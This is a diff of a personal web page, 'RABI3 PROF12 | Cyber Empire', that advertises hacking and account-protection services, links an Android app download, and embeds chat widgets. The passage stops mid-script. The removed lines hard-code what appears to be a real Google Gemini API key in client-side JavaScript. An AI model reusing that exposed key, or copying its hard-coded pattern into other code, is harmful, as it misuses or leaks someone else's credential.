@@ -1,581 +1,540 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, viewport-fit=cover">
-    <title>RABI3 PROF12 | البوطة السيبرانية</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>RABI3 PROF12 | Cyber Empire</title>
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
     <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&display=swap" rel="stylesheet">
     <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            user-select: none;
-        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
-            min-height: 100vh;
-            background: radial-gradient(circle at 30% 10%, #0a0f1f, #01040a);
+            background: #0b0f1a;
             font-family: 'Cairo', sans-serif;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            padding: 2rem;
+            color: #eef5ff;
             overflow-x: hidden;
         }
-        body::before {
-            content: "";
-            position: fixed;
-            top: 0; left: 0; width: 100%; height: 100%;
-            background: radial-gradient(circle at 20% 40%, rgba(0, 255, 255, 0.05) 0%, transparent 40%),
-                        radial-gradient(circle at 80% 70%, rgba(255, 0, 200, 0.05) 0%, transparent 50%),
-                        repeating-linear-gradient(45deg, rgba(0,255,100,0.02) 0px, rgba(0,255,100,0.02) 2px, transparent 2px, transparent 8px);
-            pointer-events: none;
-            z-index: 0;
-            animation: slowShift 25s infinite alternate;
-        }
-        @keyframes slowShift {
-            0% { background-position: 0% 0%; }
-            100% { background-position: 100% 100%; }
-        }
-        .cyber-core {
-            max-width: 1450px;
-            width: 100%;
-            background: rgba(5, 10, 20, 0.7);
-            backdrop-filter: blur(16px);
-            border-radius: 70px;
-            border: 1px solid rgba(0, 230, 250, 0.6);
-            box-shadow: 0 30px 50px rgba(0,0,0,0.7), 0 0 30px rgba(0, 230, 210, 0.4);
-            overflow: hidden;
+        .container { max-width: 1400px; margin: 0 auto; padding: 20px; }
+        .header {
+            background: rgba(3, 7, 15, 0.9);
+            backdrop-filter: blur(12px);
+            border-radius: 60px;
+            padding: 15px 30px;
+            margin-bottom: 30px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 15px;
+            border: 1px solid cyan;
+            box-shadow: 0 0 20px rgba(0, 255, 255, 0.2);
             position: relative;
             z-index: 2;
         }
-        .neon-header {
-            background: #03070fd9;
-            padding: 1.2rem 2rem;
-            border-bottom: 2px solid cyan;
-            display: flex;
-            flex-wrap: wrap;
-            justify-content: space-between;
-            align-items: center;
-            gap: 15px;
-            backdrop-filter: blur(4px);
-        }
-        .profile-area {
-            display: flex;
-            align-items: center;
-            gap: 20px;
-            flex-wrap: wrap;
-        }
-        .avatar-frame {
-            width: 75px;
-            height: 75px;
-            border-radius: 50%;
-            background: linear-gradient(135deg, cyan, magenta);
-            padding: 3px;
-            animation: glint 2.5s infinite;
-        }
-        .avatar-frame img {
-            width: 100%;
-            height: 100%;
-            object-fit: cover;
-            border-radius: 50%;
-            background: #111;
-        }
-        @keyframes glint {
-            0% { box-shadow: 0 0 0 0 rgba(0,255,255,0.5); }
-            70% { box-shadow: 0 0 0 12px rgba(0,255,200,0); }
-            100% { box-shadow: 0 0 0 0 rgba(0,255,200,0); }
-        }
-        .name-glow {
-            font-size: 2rem;
-            font-weight: 900;
-            background: linear-gradient(120deg, #ffffcc, #88ffaa);
-            -webkit-background-clip: text;
-            background-clip: text;
-            color: transparent;
-            text-shadow: 0 0 6px cyan;
-            letter-spacing: 2px;
-        }
-        .icon-links {
-            display: flex;
-            gap: 25px;
-        }
-        .social-icon {
-            font-size: 2rem;
-            color: #ddd;
+        .profile { display: flex; align-items: center; gap: 20px; }
+        .avatar { width: 70px; height: 70px; border-radius: 50%; background: linear-gradient(135deg, cyan, magenta); padding: 3px; }
+        .avatar img { width: 100%; height: 100%; object-fit: cover; border-radius: 50%; background: #111; }
+        .name { font-size: 1.8rem; font-weight: 800; background: linear-gradient(120deg, #ffffcc, #88ffaa); -webkit-background-clip: text; background-clip: text; color: transparent; text-shadow: 0 0 6px cyan; }
+        .lang-switch {
+            background: cyan;
+            color: black;
+            padding: 8px 18px;
+            border-radius: 40px;
+            cursor: pointer;
+            font-weight: bold;
             transition: 0.2s;
         }
-        .social-icon:hover {
-            transform: translateY(-5px) scale(1.1);
-            filter: drop-shadow(0 0 8px cyan);
-        }
+        .lang-switch:hover { background: magenta; color: white; }
+        .social-icons a { color: #ddd; font-size: 2rem; margin-left: 20px; transition: 0.3s; display: inline-block; }
+        .social-icons a:hover { transform: translateY(-5px) scale(1.1); filter: drop-shadow(0 0 8px cyan); }
         .fa-facebook { color: #1877f2; }
         .fa-instagram { color: #e4405f; }
-        .flex-sections {
-            display: flex;
-            flex-wrap: wrap;
-            gap: 30px;
-            padding: 2rem 2rem 2rem;
+
+        .services-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(320px, 1fr));
+            gap: 25px;
+            margin-bottom: 40px;
+            position: relative;
+            z-index: 2;
         }
-        .glass-panel {
-            flex: 1.4;
-            background: rgba(0, 0, 0, 0.5);
-            backdrop-filter: blur(12px);
-            border-radius: 44px;
-            padding: 1.8rem;
-            border: 0.5px solid rgba(0, 255, 210, 0.5);
-            transition: all 0.3s;
-            animation: fadeSlideUp 0.8s cubic-bezier(0.2, 0.9, 0.4, 1.1);
-        }
-        .request-area {
-            flex: 1.6;
-            background: rgba(0, 0, 0, 0.5);
-            backdrop-filter: blur(12px);
-            border-radius: 44px;
-            padding: 1.8rem;
-            border: 0.5px solid rgba(255, 80, 200, 0.5);
-            animation: fadeSlideUp 0.9s ease-out;
-        }
-        @keyframes fadeSlideUp {
-            from { opacity: 0; transform: translateY(30px); }
-            to { opacity: 1; transform: translateY(0); }
-        }
-        .section-title {
-            font-size: 2rem;
-            margin-bottom: 1.5rem;
-            border-left: 6px solid #0ff;
-            padding-left: 1.2rem;
-            background: linear-gradient(145deg, #e0ffee, #aaffdd);
-            -webkit-background-clip: text;
-            background-clip: text;
-            color: transparent;
-            font-weight: 900;
-            letter-spacing: 0.5px;
-        }
-        .service-entry {
-            background: #0a101ccc;
-            border-radius: 30px;
-            padding: 16px 20px;
-            margin: 20px 0;
+        .service-card {
+            background: rgba(10, 20, 30, 0.7);
+            backdrop-filter: blur(10px);
+            border-radius: 32px;
+            padding: 20px;
             border-left: 4px solid cyan;
-            transition: 0.2s;
-            display: flex;
-            align-items: flex-start;
-            gap: 18px;
-            flex-wrap: wrap;
-        }
-        .service-entry:hover {
-            background: #121d2ccc;
-            transform: scale(1.01);
-            border-left: 4px solid magenta;
-        }
-        .service-icon {
-            font-size: 2rem;
-            min-width: 50px;
-            text-align: center;
-        }
-        .service-text {
-            flex: 1;
-        }
-        .service-title {
-            font-size: 1.3rem;
-            font-weight: 800;
-            color: #eafff5;
-            margin-bottom: 5px;
-            letter-spacing: 0.3px;
-        }
-        .service-desc {
-            font-size: 1rem;
-            color: #ccf2e6;
-            line-height: 1.5;
-            font-weight: 500;
-        }
-        .input-line {
-            width: 100%;
-            background: #10161e;
-            border: none;
-            border-bottom: 2px solid #2c6b3f;
-            padding: 14px;
-            margin-bottom: 20px;
-            color: #f0f9ff;
-            font-size: 1rem;
-            border-radius: 20px;
-            outline: none;
-            font-family: 'Cairo', sans-serif;
-            font-weight: 500;
-        }
-        .input-line:focus {
-            border-bottom-color: cyan;
-            background: #16212b;
-            box-shadow: 0 0 8px cyan;
-        }
-        .awesome-btn {
-            background: linear-gradient(95deg, #0f2a2f, #021a1f);
-            border: 1px solid #00d4ff;
-            color: #efffef;
-            padding: 14px 20px;
-            width: 100%;
-            font-weight: bold;
-            border-radius: 48px;
+            transition: 0.3s;
             cursor: pointer;
-            transition: 0.2s;
+        }
+        .service-card:hover { transform: translateY(-5px); background: rgba(20, 40, 60, 0.8); border-left-color: magenta; }
+        .service-icon { font-size: 2.2rem; margin-bottom: 12px; }
+        .service-title { font-size: 1.3rem; font-weight: 800; margin-bottom: 8px; color: #ccffdd; }
+        .service-desc { color: #bbddff; font-size: 0.9rem; }
+
+        .telegram-form {
+            background: rgba(0, 0, 0, 0.6);
+            backdrop-filter: blur(12px);
+            border-radius: 40px;
+            padding: 30px;
+            margin: 30px 0;
+            border: 1px solid magenta;
+        }
+        .form-group { margin-bottom: 20px; }
+        .form-group input, .form-group textarea {
+            width: 100%;
+            padding: 14px;
+            background: #0a1a2a;
+            border: 1px solid cyan;
+            border-radius: 50px;
+            color: white;
+            font-size: 1rem;
+        }
+        .form-group textarea { border-radius: 30px; min-height: 100px; }
+        .telegram-submit {
+            background: magenta;
+            color: white;
+            font-weight: bold;
+            padding: 14px 28px;
+            border: none;
+            border-radius: 50px;
+            cursor: pointer;
             font-size: 1.1rem;
+        }
+        .telegram-submit:hover { background: cyan; color: black; box-shadow: 0 0 15px cyan; }
+
+        .messenger-btn {
+            background: #0084ff;
+            margin-top: 15px;
+        }
+        .messenger-btn:hover { background: #0066cc; }
+
+        .falling-icons {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 9999;
+            overflow: hidden;
+        }
+        .fall-icon {
+            position: absolute;
+            font-size: 28px;
+            color: #e4405f;
+            opacity: 0.7;
+            animation: fall linear infinite;
+        }
+        @keyframes fall {
+            0% { transform: translateY(-100px) rotate(0deg); opacity: 0.8; }
+            100% { transform: translateY(100vh) rotate(360deg); opacity: 0; }
+        }
+
+        .red-bot-btn {
+            position: fixed;
+            bottom: 25px;
+            right: 25px;
+            width: 65px;
+            height: 65px;
+            background: linear-gradient(145deg, #8b0000, #2c0000);
+            border-radius: 50%;
+            border: 2px solid #ff4444;
+            box-shadow: 0 0 15px #ff0000;
+            cursor: pointer;
+            z-index: 10000;
             display: flex;
+            align-items: center;
             justify-content: center;
-            gap: 16px;
-            font-family: 'Cairo', sans-serif;
         }
-        .awesome-btn:hover {
-            background: #124f5a;
-            border-color: white;
-            box-shadow: 0 0 14px cyan;
+        .red-bot-btn:hover { transform: scale(1.08); box-shadow: 0 0 25px #ff0000; }
+        .red-bot-btn i { font-size: 2rem; color: white; }
+        .bot-chat-window {
+            position: fixed;
+            bottom: 110px;
+            right: 25px;
+            width: 400px;
+            height: 550px;
+            background: rgba(20, 0, 0, 0.98);
+            backdrop-filter: blur(20px);
+            border-radius: 28px;
+            border: 2px solid #ff4444;
+            z-index: 10001;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            font-family: 'Cairo', monospace;
         }
-        .download-btn {
-            background: linear-gradient(95deg, #1e3a2f, #0a2a1a);
-            border: 1px solid #76ff76;
-            text-decoration: none;
-            margin-bottom: 20px;
+        .bot-header {
+            background: #2a0000;
+            padding: 12px;
+            border-bottom: 2px solid #ff4444;
+            display: flex;
+            justify-content: space-between;
+            color: #ff8888;
+            font-weight: bold;
         }
-        .download-btn:hover {
-            background: #2e6a3a;
-            border-color: #ccffcc;
-            box-shadow: 0 0 14px #b5ffb5;
+        .bot-messages {
+            flex: 1;
+            padding: 12px;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
         }
+        .bot-msg {
+            background: #3a0a0a;
+            align-self: flex-start;
+            border-left: 3px solid #ff4444;
+            color: #ffcccc;
+            padding: 8px 12px;
+            border-radius: 18px;
+            max-width: 85%;
+        }
+        .user-msg {
+            background: #1a2a3a;
+            align-self: flex-end;
+            color: #ccffcc;
+            padding: 8px 12px;
+            border-radius: 18px;
+            max-width: 85%;
+        }
+        .bot-input-area {
+            display: flex;
+            border-top: 1px solid #8b0000;
+            background: #150000;
+        }
+        .bot-input-area input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            padding: 12px;
+            color: white;
+            outline: none;
+        }
+        .bot-input-area button {
+            background: #8b0000;
+            border: none;
+            color: #ffaaaa;
+            padding: 0 18px;
+            cursor: pointer;
+        }
+        .hidden { display: none; }
         footer {
             text-align: center;
-            padding: 1rem 1rem 2rem;
-            font-size: 0.85rem;
-            color: #8aa5a0;
+            padding: 25px;
+            color: #6c8f8c;
+            border-top: 1px solid #2e6b5a;
+            margin-top: 30px;
         }
-        hr {
-            border-color: #2f6b4a;
-            margin: 1.5rem 0;
+        .visitor-counter {
+            background: #0a1a2a;
+            padding: 8px 15px;
+            border-radius: 50px;
+            display: inline-block;
+            margin-bottom: 10px;
+            font-size: 0.9rem;
+            color: cyan;
         }
         @media (max-width: 850px) {
-            .flex-sections { flex-direction: column; }
-            .name-glow { font-size: 1.5rem; }
-            .section-title { font-size: 1.6rem; }
-            .service-title { font-size: 1.1rem; }
+            .container { padding: 10px; }
+            .header { flex-direction: column; text-align: center; }
+            .services-grid { grid-template-columns: 1fr; }
+            .bot-chat-window { width: 90%; right: 5%; bottom: 80px; height: 500px; }
         }
     </style>
 </head>
 <body>
-<div class="cyber-core">
-    <div class="neon-header">
-        <div class="profile-area">
-            <div class="avatar-frame">
-                <img src="9.jpg" alt="avatar" onerror="this.src='https://placehold.co/85x85?text=⚡'">
-            </div>
-            <div class="name-glow">RABI3 PROF12</div>
+
+<div class="falling-icons" id="fallingIcons"></div>
+<div class="container">
+    <div class="header">
+        <div class="profile">
+            <div class="avatar"><img src="9.jpg" alt="avatar" onerror="this.src='https://placehold.co/70x70?text=⚡'"></div>
+            <div class="name" id="brandName">RABI3 PROF12</div>
         </div>
-        <div class="icon-links">
-            <a href="https://www.facebook.com/HACR97" target="_blank" class="social-icon"><i class="fab fa-facebook"></i></a>
-            <a href="https://www.instagram.com/real_rabi31" target="_blank" class="social-icon"><i class="fab fa-instagram"></i></a>
+        <div>
+            <span id="langSwitch" class="lang-switch">العربية</span>
+        </div>
+        <div class="social-icons">
+            <a href="https://www.facebook.com/HACR97" target="_blank"><i class="fab fa-facebook"></i></a>
+            <a href="https://www.instagram.com/real_rabi31" target="_blank"><i class="fab fa-instagram"></i></a>
         </div>
     </div>
 
-    <div class="flex-sections">
-        <!-- القسم الأيسر: شرح طويل جداً (22 خدمة) -->
-        <div class="glass-panel">
-            <div class="section-title"><i class="fas fa-cogs"></i> ماذا يقدم الموقع؟</div>
-            
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-shield-alt" style="color: cyan;"></i></div><div class="service-text"><div class="service-title">🛡️ حماية حسابات (استشاري)</div><div class="service-desc">تقديم استشارات أمنية وحماية ضد الاختراقات.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-download" style="color: gold;"></i></div><div class="service-text"><div class="service-title">📱 تطبيق RABI3 KL</div><div class="service-desc">إصدار حصري للتواصل السريع والمباشر، متجدد باستمرار.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-bolt" style="color: #22ffaa;"></i></div><div class="service-text"><div class="service-title">⚡ دعم فني 24/7</div><div class="service-desc">الرد على الاستفسارات عبر فيسبوك ماسنجر خلال دقائق.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-chart-line" style="color: #ffaa44;"></i></div><div class="service-text"><div class="service-title">📊 نصائح تقنية متقدمة</div><div class="service-desc">محتوى حصري لتحسين أداء الأجهزة وحمايتها.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-code-branch" style="color: #ff99cc;"></i></div><div class="service-text"><div class="service-title">🌐 استضافة كود وبرمجيات</div><div class="service-desc">رفع وتحميل برامج مخصصة، أدوات أتمتة، وأكواد مساعدة.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-user-secret" style="color: #c97eff;"></i></div><div class="service-text"><div class="service-title">🎭 فحص الثغرات (اختبار اختراق أخلاقي)</div><div class="service-desc">مسح تطبيقات الويب والأنظمة حسب الطلب والتقرير.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-database" style="color: #5dc9ff;"></i></div><div class="service-text"><div class="service-title">💾 استرجاع الملفات المحذوفة</div><div class="service-desc">محاولة استعادة البيانات في بعض الأنظمة (بشروط).</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-mobile-alt" style="color: #66ffb2;"></i></div><div class="service-text"><div class="service-title">⚙️ تعديل أداء الأندرويد</div><div class="service-desc">إعدادات مخصصة لتحسين سرعة الهواتف (بدون روت معقد).</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-lock" style="color: #ff8866;"></i></div><div class="service-text"><div class="service-title">🔒 تشفير محادثات</div><div class="service-desc">طرق آمنة للتواصل عبر التطبيقات المفضلة.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-robot" style="color: #88aaff;"></i></div><div class="service-text"><div class="service-title">🤖 أتمتة ذكية (بوتات)</div><div class="service-desc">بناء بسيط لسكريبتات أتمتة للمساعدة في المهام.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-shield-virus" style="color: #ffaa88;"></i></div><div class="service-text"><div class="service-title">🛡️ فحص الروابط المشبوهة</div><div class="service-desc">تحليل أولي للروابط المختصرة والمشبوهة.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-cloud-upload-alt" style="color: #66cccc;"></i></div><div class="service-text"><div class="service-title">📂 رفع مجاني للملفات</div><div class="service-desc">إمكانية طلب رفع ملفات مؤقتة لمساعدتك عبر الموقع.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-globe" style="color: #99ff99;"></i></div><div class="service-text"><div class="service-title">🌍 بوابتك الرقمية الشاملة</div><div class="service-desc">مركز خدمات تقنية بلمسات احترافية.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-brain" style="color: #ffbc6e;"></i></div><div class="service-text"><div class="service-title">🧠 الذكاء الاصطناعي التطبيقي</div><div class="service-desc">استشارات حول استخدام الذكاء الاصطناعي في المشاريع.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-vr-cardboard" style="color: #c9a0ff;"></i></div><div class="service-text"><div class="service-title">🎮 تجارب رقمية تفاعلية</div><div class="service-desc">ألعاب ويب صغيرة ومحاكيات (قريباً).</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-envelope" style="color: #ffae70;"></i></div><div class="service-text"><div class="service-title">📬 وساطة تسويقية</div><div class="service-desc">مساعدة في نشر الروابط والخدمات عبر الشبكات.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-handshake" style="color: #76d7ff;"></i></div><div class="service-text"><div class="service-title">🤝 شراكات تقنية</div><div class="service-desc">فرصة للتعاون مع مبرمجين ومصممين.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-newspaper" style="color: #ffaa88;"></i></div><div class="service-text"><div class="service-title">📰 أخبار الأمن السيبراني</div><div class="service-desc">متابعة التحديثات والثغرات الجديدة.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-qrcode" style="color: #b3b3ff;"></i></div><div class="service-text"><div class="service-title">📲 إنشاء رموز QR ديناميكية</div><div class="service-desc">توليد رموز QR لروابط أو نصوص.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-tachometer-alt" style="color: #f0a3ff;"></i></div><div class="service-text"><div class="service-title">⚡ تحسين سرعة الإنترنت</div><div class="service-desc">إعدادات DNS ومحولات لتحسين الاستجابة.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-wifi" style="color: #86ffc8;"></i></div><div class="service-text"><div class="service-title">🌐 إعدادات الشبكات المتقدمة</div><div class="service-desc">تهيئة الشبكات الافتراضية (VPN) بشكل مبسط.</div></div></div>
-            <div class="service-entry"><div class="service-icon"><i class="fas fa-crown" style="color: #ffd966;"></i></div><div class="service-text"><div class="service-title">👑 خدمات VIP</div><div class="service-desc">أولوية في الدعم والمزايا الحصرية (قريباً).</div></div></div>
-        </div>
-
-        <!-- القسم الأيمن: تحميل + نموذج طلب -->
-        <div class="request-area">
-            <div class="section-title"><i class="fas fa-paper-plane"></i> طلب & تحميل</div>
-            <a href="https://www.mediafire.com/file/h64a8pru72c2o45/RABI3_KL_1.0.apk/file" target="_blank" class="awesome-btn download-btn" style="display: flex;">
-                <i class="fas fa-download"></i> تحميل تطبيق RABI3 KL (7.2 ميجا)
-            </a>
-            <p style="margin-bottom: 1rem; text-align: center; color: #b4f0e0;">📲 الإصدار الرسمي 1.0 – محدث 2026</p>
-            <hr>
-            <p style="margin-bottom: 1rem;">💬 للاستفسارات أو الطلبات، املأ النموذج:</p>
-            <form id="magicForm">
-                <input type="text" id="fullName" class="input-line" placeholder="الاسم الكامل *" required>
-                <input type="email" id="emailBox" class="input-line" placeholder="بريدك الإلكتروني (اختياري)">
-                <textarea id="requestDetails" class="input-line" rows="3" placeholder="اكتب طلبك أو استفسارك بالتفصيل ..." required></textarea>
-                <button type="submit" class="awesome-btn"><i class="fab fa-facebook-messenger"></i> إرسال عبر ماسنجر</button>
-            </form>
-            <div style="text-align: center; margin-top: 1rem;"><span style="color: #7ac8ff;">📩 سيتم فتح نافذة دردشة مباشرة مع RABI3 PROF12</span></div>
-        </div>
+    <div class="services-grid" id="servicesGrid">
+        <div class="service-card" data-service="hack"><div class="service-icon"><i class="fas fa-skull"></i></div><div class="service-title en">💀 Ethical Hacking Service</div><div class="service-title ar" style="display:none;">💀 خدمة اختراق (أخلاقي)</div><div class="service-desc en">Click to request.</div><div class="service-desc ar" style="display:none;">اضغط لطلب الخدمة.</div></div>
+        <div class="service-card" data-service="protect"><div class="service-icon"><i class="fas fa-shield-alt"></i></div><div class="service-title en">🛡️ Account Protection</div><div class="service-title ar" style="display:none;">🛡️ حماية حسابات</div><div class="service-desc en">Protect your accounts.</div><div class="service-desc ar" style="display:none;">احمِ حساباتك.</div></div>
+        <div class="service-card" data-service="consult"><div class="service-icon"><i class="fas fa-user-secret"></i></div><div class="service-title en">🎭 Vulnerability Assessment</div><div class="service-title ar" style="display:none;">🎭 فحص ثغرات واستشارة</div><div class="service-desc en">Consult a cyber expert.</div><div class="service-desc ar" style="display:none;">استشر خبيراً.</div></div>
+        <div class="service-card" data-service="app"><div class="service-icon"><i class="fas fa-download"></i></div><div class="service-title en">📱 RABI3 KL App</div><div class="service-title ar" style="display:none;">📱 تطبيق RABI3 KL</div><div class="service-desc en">Download exclusive app.</div><div class="service-desc ar" style="display:none;">تحميل التطبيق الحصري.</div></div>
     </div>
+
+    <div class="telegram-form">
+        <h3 id="tgTitle" class="en">📩 Send me a message (Telegram)</h3>
+        <h3 id="tgTitleAr" class="ar" style="display:none;">📩 أرسل لي رسالة (تليجرام)</h3>
+        <form id="tgForm">
+            <div class="form-group"><input type="text" id="tgName" placeholder="Your name" class="en"><input type="text" id="tgNameAr" placeholder="اسمك" class="ar" style="display:none;"></div>
+            <div class="form-group"><textarea id="tgMsg" placeholder="Your message..." class="en"></textarea><textarea id="tgMsgAr" placeholder="رسالتك..." class="ar" style="display:none;"></textarea></div>
+            <button type="submit" class="telegram-submit"><i class="fab fa-telegram"></i> <span class="en">Send to Telegram</span><span class="ar" style="display:none;">إرسال إلى تليجرام</span></button>
+        </form>
+        <div id="tgResult"></div>
+        <button id="messengerBtn" class="telegram-submit messenger-btn"><i class="fab fa-facebook-messenger"></i> <span class="en">Chat on Messenger</span><span class="ar" style="display:none;">محادثة عبر ماسنجر</span></button>
+    </div>
+
     <footer>
-        🔷 RABI3 PROF12 – الإمبراطورية السيبرانية – تكنولوجيا بلا حدود 🔷
+        <div id="visitorCounter" class="visitor-counter">👥 Visitors today: loading...</div>
+        <div>🔷 RABI3 PROF12 – Cyber Empire – Technology without limits 🔷</div>
     </footer>
 </div>
 
-<!-- ==================== بوت Google Gemini الذكي (مفاتيح جديدة) ==================== -->
-<style>
-    .gemini-btn {
-        position: fixed;
-        bottom: 25px;
-        right: 25px;
-        width: 65px;
-        height: 65px;
-        background: linear-gradient(145deg, #0a2a3a, #001a2a);
-        border-radius: 50%;
-        border: 2px solid #00eaff;
-        box-shadow: 0 0 15px #00eaff;
-        cursor: pointer;
-        z-index: 9999;
-        display: flex;
-        align-items: center;
-        justify-content: center;
-        transition: 0.3s;
-    }
-    .gemini-btn:hover {
-        transform: scale(1.08);
-        box-shadow: 0 0 25px #00eaff;
-    }
-    .gemini-btn i {
-        font-size: 2rem;
-        color: white;
-    }
-    .gemini-chat {
-        position: fixed;
-        bottom: 110px;
-        right: 25px;
-        width: 370px;
-        height: 520px;
-        background: rgba(10, 20, 30, 0.96);
-        backdrop-filter: blur(20px);
-        border-radius: 28px;
-        border: 1px solid #00eaff;
-        box-shadow: 0 10px 30px rgba(0,0,0,0.6);
-        z-index: 10000;
-        display: flex;
-        flex-direction: column;
-        overflow: hidden;
-        font-family: 'Cairo', monospace;
-    }
-    .gemini-chat .chat-header {
-        background: #0a1a2a;
-        padding: 12px 18px;
-        border-bottom: 1px solid #00eaff;
-        display: flex;
-        justify-content: space-between;
-        color: #ccffff;
-        font-weight: bold;
-    }
-    .gemini-chat .chat-header i {
-        cursor: pointer;
-    }
-    .gemini-chat .chat-messages {
-        flex: 1;
-        padding: 12px;
-        overflow-y: auto;
-        display: flex;
-        flex-direction: column;
-        gap: 12px;
-    }
-    .gemini-chat .message {
-        max-width: 85%;
-        padding: 9px 14px;
-        border-radius: 20px;
-        font-size: 0.9rem;
-        line-height: 1.45;
-    }
-    .gemini-chat .user-msg {
-        background: #0f2a3a;
-        align-self: flex-end;
-        border-bottom-right-radius: 5px;
-        color: #eafff0;
-    }
-    .gemini-chat .bot-msg {
-        background: #16212b;
-        align-self: flex-start;
-        border-bottom-left-radius: 5px;
-        color: #d4ffd4;
-        border-left: 3px solid #00eaff;
-    }
-    .gemini-chat .chat-input {
-        display: flex;
-        border-top: 1px solid #2e6b5a;
-        background: #030c15;
-    }
-    .gemini-chat .chat-input input {
-        flex: 1;
-        background: transparent;
-        border: none;
-        padding: 14px;
-        color: white;
-        outline: none;
-    }
-    .gemini-chat .chat-input button {
-        background: #0f2e3a;
-        border: none;
-        color: #00eaff;
-        padding: 0 20px;
-        cursor: pointer;
-        font-weight: bold;
-    }
-    .hidden {
-        display: none;
-    }
-    .typing {
-        opacity: 0.7;
-        font-style: italic;
-    }
-</style>
-
-<div id="geminiBtn" class="gemini-btn">
-    <i class="fas fa-robot"></i>
-</div>
-
-<div id="geminiChat" class="gemini-chat hidden">
-    <div class="chat-header">
-        <span>🧠 Google Gemini | مساعد ذكي فائق</span>
-        <i class="fas fa-times" id="closeGeminiChat"></i>
-    </div>
-    <div class="chat-messages" id="geminiMessages">
-        <div class="message bot-msg">✨ مرحباً! أنا Gemini، ذكاء اصطناعي من Google. اسألني أي شيء. 😎</div>
-    </div>
-    <div class="chat-input">
-        <input type="text" id="geminiInput" placeholder="اكتب سؤالك...">
-        <button id="geminiSend">إرسال</button>
-    </div>
+<div id="redBotBtn" class="red-bot-btn"><i class="fas fa-skull"></i></div>
+<div id="botChatWindow" class="bot-chat-window hidden">
+    <div class="bot-header"><span id="botTitle">⚠️ Combat AI</span><i class="fas fa-times" id="closeBotChat"></i></div>
+    <div class="bot-messages" id="botMessages"><div class="bot-msg" id="welcomeMsgEn">🔥 I am Rabie, a cybersecurity expert. Click any service or ask me directly.</div><div class="bot-msg" id="welcomeMsgAr" style="display:none;">🔥 أنا ربيع، خبير أمن سيبراني. اضغط على أي خدمة أو اسألني مباشرة.</div></div>
+    <div class="bot-input-area"><input type="text" id="botInput" placeholder="Type your question..."><button id="sendBotMsg">Send</button></div>
 </div>
 
 <script>
-    (function() {
-        // ---------- مفتاح Google Gemini API (الذي قدمته) ----------
-        const API_KEY = 'AIzaSyDDapUE7B0ddShSQIXZMtvA5yRykVqiDoI';
-        const API_URL = `https://generativelanguage.googleapis.com/v1beta/models/gemini-2.0-flash:generateContent?key=${API_KEY}`;
+    // ========== اللغة ==========
+    let currentLang = 'en';
+    function updateLanguage() {
+        const isEn = currentLang === 'en';
+        document.querySelectorAll('.en').forEach(el => el.style.display = isEn ? 'block' : 'none');
+        document.querySelectorAll('.ar').forEach(el => el.style.display = isEn ? 'none' : 'block');
+        document.getElementById('brandName').innerText = isEn ? 'RABI3 PROF12' : 'رابح بروف 12';
+        document.getElementById('langSwitch').innerText = isEn ? 'العربية' : 'English';
+        document.getElementById('botTitle').innerText = isEn ? '⚠️ Combat AI' : '⚠️ الذكاء الاصطناعي القتالي';
+        document.getElementById('welcomeMsgEn').style.display = isEn ? 'block' : 'none';
+        document.getElementById('welcomeMsgAr').style.display = isEn ? 'none' : 'block';
+        document.getElementById('botInput').placeholder = isEn ? 'Type your question...' : 'اكتب سؤالك...';
+        document.getElementById('sendBotMsg').innerText = isEn ? 'Send' : 'إرسال';
+    }
+    document.getElementById('langSwitch').addEventListener('click', () => {
+        currentLang = currentLang === 'en' ? 'ar' : 'en';
+        updateLanguage();
+    });
+    updateLanguage();
 
-        // عناصر الواجهة
-        const btn = document.getElementById('geminiBtn');
-        const chatWin = document.getElementById('geminiChat');
-        const closeBtn = document.getElementById('closeGeminiChat');
-        const inputEl = document.getElementById('geminiInput');
-        const sendBtn = document.getElementById('geminiSend');
-        const messagesDiv = document.getElementById('geminiMessages');
+    // ========== أيقونات متساقطة ==========
+    function createFallingIcon() {
+        const icons = ['<i class="fab fa-instagram"></i>', '<i class="fab fa-instagram"></i>', '<i class="fas fa-hashtag"></i>', '<i class="fas fa-skull"></i>', '<i class="fas fa-bug"></i>'];
+        const icon = document.createElement('div');
+        icon.className = 'fall-icon';
+        icon.innerHTML = icons[Math.floor(Math.random() * icons.length)];
